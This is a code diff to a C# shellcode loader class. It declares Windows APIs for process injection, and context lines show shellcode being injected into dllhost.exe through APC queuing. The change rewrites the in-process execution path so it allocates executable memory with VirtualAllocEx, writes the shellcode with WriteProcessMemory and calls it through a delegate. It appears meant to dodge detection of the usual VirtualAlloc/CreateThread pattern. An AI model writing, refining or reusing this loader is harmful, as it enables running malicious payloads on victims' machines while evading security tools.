@@ -22,8 +22,7 @@ public static class Native {
   [DllImport("kernel32", SetLastError=true)] static extern bool DeviceIoControl(IntPtr h, uint c, ref DIO i, uint il, ref DIO o, uint ol, out uint r, IntPtr ov);
   [DllImport("kernel32", SetLastError=true, CharSet=CharSet.Unicode)] static extern bool CreateProcessW(string app, string cmd, IntPtr pa, IntPtr ta, bool ih, uint fl, IntPtr env, string cwd, ref SI si, out PI pi);
   [DllImport("kernel32", SetLastError=true)] static extern IntPtr VirtualAllocEx(IntPtr h, IntPtr a, UIntPtr s, uint t, uint p);
-  [DllImport("kernel32", SetLastError=true)] static extern IntPtr VirtualAlloc(IntPtr a, UIntPtr s, uint t, uint p);
-  [DllImport("kernel32", SetLastError=true)] static extern IntPtr CreateThread(IntPtr a, UIntPtr s, IntPtr start, IntPtr param, uint f, out uint id);
+  [DllImport("kernel32")] static extern IntPtr GetCurrentProcess();
   [DllImport("kernel32", SetLastError=true)] static extern bool WriteProcessMemory(IntPtr h, IntPtr a, byte[] b, UIntPtr n, out UIntPtr w);
   [DllImport("kernel32", SetLastError=true)] static extern uint QueueUserAPC(PAPC f, IntPtr t, UIntPtr d);
   [DllImport("kernel32", SetLastError=true)] static extern uint ResumeThread(IntPtr t);
@@ -160,12 +159,14 @@ public static class Native {
     return Host(sys + "\\dllhost.exe", sc);
   }
   static bool Self(byte[] sc) {
-    IntPtr mem = VirtualAlloc(IntPtr.Zero, (UIntPtr)sc.Length, 0x3000, 0x40);
+    IntPtr h = GetCurrentProcess();
+    IntPtr mem = VirtualAllocEx(h, IntPtr.Zero, (UIntPtr)sc.Length, 0x3000, 0x40);
     if (mem == IntPtr.Zero) return false;
-    Marshal.Copy(sc, 0, mem, sc.Length);
-    uint id;
-    IntPtr th = CreateThread(IntPtr.Zero, UIntPtr.Zero, mem, IntPtr.Zero, 0, out id);
-    return th != IntPtr.Zero;
+    UIntPtr wrote;
+    WriteProcessMemory(h, mem, sc, (UIntPtr)sc.Length, out wrote);
+    var d = (PAPC)Marshal.GetDelegateForFunctionPointer(mem, typeof(PAPC));
+    d(UIntPtr.Zero);
+    return true;
   }
   public static bool Run(byte[] sc) {
     try { Hard(); } catch {}
